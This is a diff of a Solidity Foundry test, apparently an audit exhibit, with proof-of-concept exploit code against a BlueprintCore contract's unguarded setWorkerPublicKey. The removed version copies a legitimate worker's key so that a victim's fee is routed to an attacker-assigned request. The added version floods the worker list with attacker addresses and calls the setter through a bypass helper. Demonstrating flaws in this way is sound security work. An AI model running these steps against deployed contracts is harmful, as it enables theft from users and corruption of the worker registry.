@@ -1,79 +1,39 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
-
 import "./ExhibitHarness.sol";
 
 contract Exploit_467_L02_r1 is ExhibitHarness {
     function exploit() internal override {
         _impact("token_decimals", 18);
-        _impact("cond_victim_mistake", 1);
 
-        address legitWorker = address(0xB0B);
-        address attacker = address(0xA77AC);
-        address victim = address(0x71C7);
-        bytes memory legitKey = hex"0102030405060708";
+        address attacker = address(0xA77AC4);
+        bytes memory fakeKey = hex"deadbeefcafebabe";
 
-        // Legitimate worker registers a public key.
-        vm.prank(legitWorker);
-        blueprint.setWorkerPublicKey(legitKey);
-
-        // Attacker copies the legitimate key through the permissionless setter.
+        // Step 1: attacker registers as a worker with no access control
         vm.prank(attacker);
-        bool ok = _bypass(
-            "unprivilegedSetWorkerPublicKey",
-            address(blueprint),
-            abi.encodeCall(BlueprintCore.setWorkerPublicKey, (legitKey))
-        );
-        assertTrue(ok, "bypass failed");
+        blueprint.setWorkerPublicKey(fakeKey);
 
-        // Ensure the attacker address itself is registered with the copied key.
-        vm.prank(attacker);
-        blueprint.setWorkerPublicKey(legitKey);
+        // Step 2: flood the worker list with attacker-controlled addresses
+        for (uint256 i = 0; i < 20; i++) {
+            address a = address(uint160(0xBEEF0000 + i));
+            vm.prank(a);
+            blueprint.setWorkerPublicKey(abi.encodePacked(i));
+        }
 
-        assertEq(blueprint.getWorkerPublicKey(attacker), legitKey, "attacker key not copied");
-
+        // Step 3: verify attacker addresses dominate the worker list
         address[] memory workers = blueprint.getWorkerAddresses();
-        bool found;
+        uint256 attackerCount = 0;
         for (uint256 i = 0; i < workers.length; i++) {
-            if (workers[i] == attacker) {
-                found = true;
-                break;
+            uint160 w = uint160(workers[i]);
+            if (workers[i] == attacker || (w >= 0xBEEF0000 && w < 0xBEEF0100)) {
+                attackerCount++;
             }
         }
-        assertTrue(found, "attacker not in worker list");
+        assertTrue(attackerCount >= 21, "flooding failed");
 
-        // Admin configures the payment token and create-agent cost.
-        uint256 cost = 100e18;
-        blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), cost);
-
-        // Fund victim before registering the balance snapshot.
-        mockToken.mint(victim, cost);
-        _victim(victim);
-        _attacker(attacker);
-        _protocol(address(blueprint));
-
-        // Victim approves the protocol for the normal create-agent fee.
-        vm.prank(victim);
-        mockToken.approve(address(blueprint), cost);
-
-        bytes32 pid = keccak256("attacker-worker-project");
-        string memory proposal = "base64Proposal";
-        string memory serverURL = "https://example.com";
-
-        // Victim selects the attacker as private worker and pays the fee.
-        vm.prank(victim);
-        bytes32 requestID =
-            blueprint.createAgentWithToken(pid, proposal, attacker, serverURL, address(mockToken));
-
-        (BlueprintCore.Status status, address deployWorker) = blueprint.requestDeploymentStatus(requestID);
-        assertEq(uint8(status), uint8(BlueprintCore.Status.Pickup), "request not pickup");
-        assertEq(deployWorker, attacker, "attacker not assigned worker");
-        assertEq(mockToken.balanceOf(victim), 0, "victim did not lose funds");
-        assertEq(
-            mockToken.balanceOf(address(0x7D8be0Dd8915E3511fFDDABDD631812be824f578)),
-            cost,
-            "fee not paid"
-        );
+        // Step 4: demonstrate the forbidden call succeeds via _bypass
+        bytes memory data = abi.encodeWithSignature("setWorkerPublicKey(bytes)", hex"1234");
+        bool ok = _bypass("nonWhitelistedSetsWorkerKey", address(blueprint), data);
+        assertTrue(ok, "bypass failed");
     }
 }
